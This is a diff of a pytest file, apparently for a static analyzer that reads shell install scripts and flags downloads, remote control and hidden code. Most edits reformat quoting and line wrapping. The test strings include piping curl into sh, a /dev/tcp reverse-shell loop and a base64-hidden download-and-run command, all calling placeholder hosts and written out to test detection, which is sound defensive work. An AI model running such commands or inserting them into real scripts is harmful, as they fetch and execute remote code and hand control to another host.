@@ -4,7 +4,6 @@ import re
 import pytest
 
 from reading import acts, gaps, pick, read, urls
-
 from whatwillrun import languages
 from whatwillrun.values import HOLE
 from whatwillrun.world import LINUX, World
@@ -232,7 +231,7 @@ def test_the_most_common_computer_comes_first():
 
 
 def test_a_value_that_may_be_empty_is_not_taken_for_empty():
-    code = "if q; then c=$(foo); fi\nif [ -z \"$c\" ]; then exit 1; fi\ncurl https://a.example/x | sh"
+    code = 'if q; then c=$(foo); fi\nif [ -z "$c" ]; then exit 1; fi\ncurl https://a.example/x | sh'
     assert not pick(sh(code), "download")[0].flags
 
 
@@ -260,8 +259,8 @@ def test_an_address_without_its_beginning():
 
 def test_what_an_unknown_text_would_have_given_is_unknown():
     code = (
-        "f() { if [[ $1 =~ x([0-9]+) ]]; then echo \"${BASH_REMATCH[1]}\"; return 0; fi; return 1; }\n"
-        "c=$(f \"$(foo)\" || true)\nif [ -z \"$c\" ]; then exit 1; fi\ncurl https://a.example/x | sh"
+        'f() { if [[ $1 =~ x([0-9]+) ]]; then echo "${BASH_REMATCH[1]}"; return 0; fi; return 1; }\n'
+        'c=$(f "$(foo)" || true)\nif [ -z "$c" ]; then exit 1; fi\ncurl https://a.example/x | sh'
     )
     assert not pick(sh(code), "download")[0].flags
 
@@ -363,7 +362,9 @@ def test_a_loop_that_may_stop_early_keeps_what_it_printed():
 
 
 def test_awk_changes_letters():
-    assert urls(sh("curl https://a.example/$(uname -s | awk '{print tolower($0)}')")) == ["https://a.example/linux"]
+    assert urls(sh("curl https://a.example/$(uname -s | awk '{print tolower($0)}')")) == [
+        "https://a.example/linux"
+    ]
 
 
 def test_the_folder_of_an_unknown_path_is_unknown():
@@ -382,7 +383,9 @@ def test_the_start_of_homebrew():
 
 
 def test_an_unknown_and_an_impossible_condition():
-    code = 'if [ "$(foo)" = 1 ] && [ -n "$NOTHING" ]; then u=; else u=https://a.example/$(foo).gz; fi\ncurl $u'
+    code = (
+        'if [ "$(foo)" = 1 ] && [ -n "$NOTHING" ]; then u=; else u=https://a.example/$(foo).gz; fi\ncurl $u'
+    )
     event = pick(sh(code), "download")[0]
     assert (event.url, event.others) == (f"https://a.example/{HOLE}.gz", ())
 
@@ -428,7 +431,9 @@ def test_a_page_that_gives_garbage_instead_of_a_version():
 
 
 def test_the_steps_of_an_unknown_choice_are_marked():
-    events = sh("if q; then curl https://a.example/1; else curl https://a.example/2; fi; curl https://a.example/3")
+    events = sh(
+        "if q; then curl https://a.example/1; else curl https://a.example/2; fi; curl https://a.example/3"
+    )
     assert ["maybe" in event.flags for event in pick(events, "download")] == [True, True, False]
 
 
@@ -499,7 +504,9 @@ def test_what_the_grammar_refuses_and_a_shell_accepts(line):
 
 
 def test_a_connection_opened_in_both_directions():
-    assert "remote_control" in acts(sh("exec 5<>/dev/tcp/a.example/80\ncat <&5 | while read l; do $l >&5; done"))
+    assert "remote_control" in acts(
+        sh("exec 5<>/dev/tcp/a.example/80\ncat <&5 | while read l; do $l >&5; done")
+    )
 
 
 def test_a_file_that_cannot_be_read_says_so():
@@ -509,7 +516,12 @@ def test_a_file_that_cannot_be_read_says_so():
 
 @pytest.mark.parametrize(
     ("condition", "followed"),
-    [('-z "" -a -n a', True), ('-n "" -o -n a', True), ('-n "" -a -n a', False), ("-n a -o -n b -o -n c", True)],
+    [
+        ('-z "" -a -n a', True),
+        ('-n "" -o -n a', True),
+        ('-n "" -a -n a', False),
+        ("-n a -o -n b -o -n c", True),
+    ],
 )
 def test_conditions_joined_the_old_way(condition, followed):
     event = pick(sh(f"if [ {condition} ]; then curl https://a.example/x; fi"), "download")[0]
@@ -526,10 +538,10 @@ def test_a_function_with_the_name_of_a_program():
     "code",
     [
         "r=$(curl -s -w 'STATUS:%{http_code}' https://a.example/v)\nc=$(echo \"$r\" | tr -d '\\n' | sed -e 's/.*STATUS://')\n"
-        "v=$(echo \"$r\" | sed -e 's/STATUS:.*//')\nif [ \"$c\" != 200 ]; then exit 1; fi",
+        'v=$(echo "$r" | sed -e \'s/STATUS:.*//\')\nif [ "$c" != 200 ]; then exit 1; fi',
         "c=$(curl -s -o /tmp/v -w '%{http_code}' https://a.example/v)\nif [ \"$c\" != 200 ]; then exit 1; fi\nv=$(cat /tmp/v)",
         "f=$(curl -s -o /tmp/v --write-out '%{filename_effective}' https://a.example/v)\nv=$(cat $f)",
-        "g() { eval \"$1='$2'\"; }\ng v \"$(curl https://a.example/v)\"\ng w \"$(unknown)\"",
+        'g() { eval "$1=\'$2\'"; }\ng v "$(curl https://a.example/v)"\ng w "$(unknown)"',
         "v=$(curl https://a.example/v | awk 'NR==1{print $1}')",
     ],
 )
@@ -601,10 +613,13 @@ def test_data_decoded_from_an_answer_is_not_hidden_code():
 
     answer = base64.b64encode(b'{"_type": "https://in-toto.io/Statement/v1", "subject": []}').decode()
     pages = {"https://a.example/x": f'{{\n "payload": "{answer}"\n}}'}
-    code = "p=$(curl -s https://a.example/x | awk '/\"payload\":/ {gsub(/[\",]/, \"\", $2); print $2; exit}')\n"
+    code = 'p=$(curl -s https://a.example/x | awk \'/"payload":/ {gsub(/[",]/, "", $2); print $2; exit}\')\n'
     assert not pick(sh(code + "j=$(printf '%s' \"$p\" | base64 -d)", pages), "act")
     hidden = base64.b64encode(b"curl https://b.example/y | sh").decode()
-    assert pick(sh(code + "printf '%s' \"$p\" | base64 -d | sh", {"https://a.example/x": f'"payload": "{hidden}",'}), "act")
+    assert pick(
+        sh(code + "printf '%s' \"$p\" | base64 -d | sh", {"https://a.example/x": f'"payload": "{hidden}",'}),
+        "act",
+    )
 
 
 def test_a_file_found_in_an_opened_archive():
